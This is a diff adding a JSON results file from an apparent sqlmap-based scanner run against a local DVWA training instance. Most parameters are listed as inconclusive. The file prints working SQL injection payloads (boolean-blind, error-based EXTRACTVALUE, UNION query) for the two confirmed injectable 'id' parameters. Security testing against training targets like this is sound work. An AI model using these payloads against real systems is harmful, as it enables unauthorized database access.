@@ -1,0 +1,93 @@
+{
+  "tool": "sqlmap_check",
+  "url": "http://localhost:8081",
+  "endpoints_found": 9,
+  "discovery": "crawl",
+  "vulnerable_endpoints": [
+    "/vulnerabilities/sqli/ (parameter id)",
+    "/vulnerabilities/sqli_blind/ (parameter id)"
+  ],
+  "status": "completed",
+  "vulnerable": true,
+  "app_profile": "dvwa",
+  "risk_level": "critical",
+  "endpoints_tested": 9,
+  "test_results": [
+    {
+      "url": "http://localhost:8081/vulnerabilities/fi/",
+      "param": "page",
+      "status": "inconclusive",
+      "vulnerable": false,
+      "note": "parameter 'page' does not change the response: it is probably not a parameter of this endpoint, so this test cannot confirm or reject the claim"
+    },
+    {
+      "url": "http://localhost:8081/instructions.php",
+      "param": "doc",
+      "status": "inconclusive",
+      "vulnerable": false,
+      "note": "parameter 'doc' does not change the response: it is probably not a parameter of this endpoint, so this test cannot confirm or reject the claim"
+    },
+    {
+      "url": "http://localhost:8081/vulnerabilities/brute/",
+      "param": "username",
+      "status": "inconclusive",
+      "vulnerable": false,
+      "note": "parameter 'username' does not change the response: it is probably not a parameter of this endpoint, so this test cannot confirm or reject the claim"
+    },
+    {
+      "url": "http://localhost:8081/vulnerabilities/brute/",
+      "param": "password",
+      "status": "inconclusive",
+      "vulnerable": false,
+      "note": "parameter 'password' does not change the response: it is probably not a parameter of this endpoint, so this test cannot confirm or reject the claim"
+    },
+    {
+      "url": "http://localhost:8081/vulnerabilities/csrf/",
+      "param": "password_new",
+      "status": "inconclusive",
+      "vulnerable": false,
+      "note": "parameter 'password_new' does not change the response: it is probably not a parameter of this endpoint, so this test cannot confirm or reject the claim"
+    },
+    {
+      "url": "http://localhost:8081/vulnerabilities/csrf/",
+      "param": "password_conf",
+      "status": "inconclusive",
+      "vulnerable": false,
+      "note": "parameter 'password_conf' does not change the response: it is probably not a parameter of this endpoint, so this test cannot confirm or reject the claim"
+    },
+    {
+      "url": "http://localhost:8081/vulnerabilities/sqli/",
+      "param": "id",
+      "status": "completed",
+      "vulnerable": true,
+      "verdict_line": "sqlmap identified the following injection point(s) with a total of 171 HTTP(s) requests:",
+      "payloads": [
+        "Type: boolean-based blind",
+        "Payload: id=1' OR NOT 4073=4073#&Submit=Submit",
+        "Type: error-based",
+        "Payload: id=1' AND EXTRACTVALUE(7721,CONCAT(0x5c,0x71766a7071,(SELECT (ELT(7721=7721,1))),0x716a6b7671))-- uLWd&Submit=Submit",
+        "Type: UNION query",
+        "Payload: id=1' UNION ALL SELECT CONCAT(0x71766a7071,0x50416b52564e726970634f70457147795876565353684656444a566a5a487a48597a72444453796e,0x716a6b7671),NULL#&Submit=Submit"
+      ]
+    },
+    {
+      "url": "http://localhost:8081/vulnerabilities/sqli_blind/",
+      "param": "id",
+      "status": "completed",
+      "vulnerable": true,
+      "verdict_line": "sqlmap identified the following injection point(s) with a total of 234 HTTP(s) requests:",
+      "payloads": [
+        "Type: boolean-based blind",
+        "Payload: id=1' AND 1278=1278 AND 'NveZ'='NveZ&Submit=Submit"
+      ]
+    },
+    {
+      "url": "http://localhost:8081/vulnerabilities/xss_r/",
+      "param": "name",
+      "status": "completed",
+      "vulnerable": false,
+      "verdict_line": "[21:25:10] [CRITICAL] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. Rerun without providing the option '--technique'. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent'"
+    }
+  ],
+  "note": "POST endpoints (e.g. login) are not tested by this tool yet"
+}
